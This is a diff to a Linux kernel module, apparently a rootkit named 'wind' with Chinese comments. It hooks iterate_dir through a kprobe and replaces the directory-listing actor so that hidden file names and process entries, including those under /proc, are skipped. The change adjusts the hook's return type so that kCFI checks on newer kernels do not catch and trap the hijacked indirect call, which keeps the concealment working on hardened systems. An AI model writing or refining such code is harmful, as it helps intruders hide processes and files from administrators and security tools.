@@ -49,11 +49,15 @@ static int   hidden_pid_count = 0;
  * 进入时把 ctx->actor 换成自己的包装函数, 隐藏项直接跳过, 其余原样转给
  * 真正的 actor。与具体 filldir 实现无关, /proc 的 proc_readdir 也覆盖。
  */
-typedef bool (*dir_actor_t)(struct dir_context *, const char *, int,
-			    loff_t, u64, unsigned int);
+/*
+ * filldir_t 的返回类型随内核版本变化(5.x 是 int, 6.x 是 bool)。
+ * 用 typeof 从一个 filldir_t 调用表达式推出返回类型, 保证和内核
+ * 完全一致 —— 否则 kCFI 会对间接调用做类型哈希校验并 trap。
+ */
+typedef __typeof__(((filldir_t)0)(NULL, NULL, 0, 0, 0, 0)) hide_ret_t;
 
 static struct kprobe kp_iterate_dir;
-static dir_actor_t hide_orig_actor[NR_CPUS];
+static filldir_t hide_orig_actor[NR_CPUS];
 #define hide_slot() (&hide_orig_actor[raw_smp_processor_id()])
 
 /* 诊断计数: /sys/module/wind/parameters/diag */
@@ -62,8 +66,9 @@ u64 g_wind_hide_calls;
 int g_wind_hide_probes;
 
 static bool name_is_hidden(const char *name, int namlen);
-static bool hide_actor(struct dir_context *ctx, const char *name, int namlen,
-		       loff_t offset, u64 ino, unsigned int d_type);
+static hide_ret_t hide_actor(struct dir_context *ctx, const char *name,
+			     int namlen, loff_t offset, u64 ino,
+			     unsigned int d_type);
 
 static int iterate_dir_pre(struct kprobe *p, struct pt_regs *regs)
 {
@@ -87,10 +92,11 @@ static int iterate_dir_pre(struct kprobe *p, struct pt_regs *regs)
 	return 0;
 }
 
-static bool hide_actor(struct dir_context *ctx, const char *name, int namlen,
-		       loff_t offset, u64 ino, unsigned int d_type)
+static hide_ret_t hide_actor(struct dir_context *ctx, const char *name,
+			     int namlen, loff_t offset, u64 ino,
+			     unsigned int d_type)
 {
-	dir_actor_t orig = *hide_slot();
+	filldir_t orig = *hide_slot();
 
 	g_wind_hide_calls++;
 	if (name && namlen > 0 && name_is_hidden(name, namlen)) {
